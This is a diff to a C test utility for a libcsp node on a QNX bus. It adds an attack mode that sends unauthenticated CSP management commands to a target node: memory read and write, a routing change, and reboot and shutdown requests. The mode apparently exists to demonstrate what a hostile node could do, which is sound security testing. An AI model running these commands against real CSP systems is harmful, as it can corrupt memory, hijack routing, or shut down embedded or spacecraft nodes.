@@ -8,10 +8,13 @@
  */
 
 #include <csp/csp.h>
+#include <csp/csp_cmp.h>
+#include <arpa/inet.h>
 #include <csp/interfaces/csp_if_qnxbus.h>
 
 #include <pthread.h>
 #include <stdio.h>
+#include <string.h>
 #include <stdlib.h>
 #include <time.h>
 #include <unistd.h>
@@ -50,9 +53,9 @@ int main(int argc, char * argv[]) {
 
 	const char * path = NULL;
 	const char * name = "node";
-	int addr = -1, target = -1, count = 5, size = 32, quiet = 0, opt;
+	int addr = -1, target = -1, count = 5, size = 32, quiet = 0, linger = 0, attack = 0, opt;
 
-	while ((opt = getopt(argc, argv, "a:n:p:c:s:d:qh")) != -1) {
+	while ((opt = getopt(argc, argv, "a:n:p:c:s:d:x:kqh")) != -1) {
 		switch (opt) {
 			case 'a': addr = atoi(optarg); break;
 			case 'n': name = optarg; break;
@@ -61,6 +64,8 @@ int main(int argc, char * argv[]) {
 			case 's': size = atoi(optarg); break;
 			case 'd': path = optarg; break;
 			case 'q': quiet = 1; break;
+			case 'x': linger = atoi(optarg); break;
+			case 'k': attack = 1; break;
 			default:
 				fprintf(stderr, "cspnode -a addr [-n name] [-p target [-c count] [-s size] [-q]] [-d bus-device]\n");
 				return opt == 'h' ? 0 : 2;
@@ -75,7 +80,8 @@ int main(int argc, char * argv[]) {
 	csp_conf.model = "cspnode";
 	csp_init();
 
-	int ret = csp_qnxbus_open_and_add_interface(path, (uint16_t)addr, name, NULL);
+	csp_iface_t * bus = NULL;
+	int ret = csp_qnxbus_open_and_add_interface(path, (uint16_t)addr, name, &bus);
 	if (ret != CSP_ERR_NONE) {
 		fprintf(stderr, "cspnode: cannot join the bus as %d: %s\n", addr,
 				ret == CSP_ERR_USED ? "address already in use" : ret == CSP_ERR_INVAL ? "address not on this bus" : "bus not available");
@@ -91,6 +97,28 @@ int main(int argc, char * argv[]) {
 		fflush(stdout);
 		pause();
 		return 0;
+	}
+
+	if (attack) {
+		/* What a hostile node would try against a stock libcsp node: read
+		 * memory at address 0, write memory, change a route, reboot. */
+		struct csp_cmp_message msg;
+		memset(&msg, 0, sizeof(msg));
+		msg.peek.len = 4;
+		printf("memory read:  %s\n", csp_cmp_peek((uint16_t)target, 300, &msg) == CSP_ERR_NONE ? "ANSWERED" : "no reply");
+		memset(&msg, 0, sizeof(msg));
+		msg.poke.len = 4;
+		printf("memory write: %s\n", csp_cmp_poke((uint16_t)target, 300, &msg) == CSP_ERR_NONE ? "ANSWERED" : "no reply");
+		memset(&msg, 0, sizeof(msg));
+		msg.route_set_v2.dest_node = htons(1);
+		msg.route_set_v2.next_hop_via = htons(17);
+		msg.route_set_v2.netmask = htons(14);
+		strcpy(msg.route_set_v2.interface, "BUS");
+		printf("route change: %s\n", csp_cmp_route_set_v2((uint16_t)target, 300, &msg) == CSP_ERR_NONE ? "ANSWERED" : "no reply");
+		csp_reboot((uint16_t)target);
+		csp_shutdown((uint16_t)target);
+		printf("reboot and shutdown requests sent\n");
+		usleep(300000);
 	}
 
 	/* csp_ping() reports whole milliseconds, so time the round trip here. */
@@ -118,5 +146,15 @@ int main(int argc, char * argv[]) {
 		printf("round trip min %.0f us, mean %.0f us, max %.0f us (%d byte payload)\n", min, sum / ok, max, size);
 	}
 	printf("%d of %d pings answered\n", ok, count);
+	fflush(stdout);
+
+	/* Leave the bus the tidy way, then show that the address is free while
+	 * this process is still alive. */
+	if (linger > 0) {
+		csp_qnxbus_close(bus);
+		printf("left the bus\n");
+		fflush(stdout);
+		sleep((unsigned int)linger);
+	}
 	return ok == count ? 0 : 1;
 }
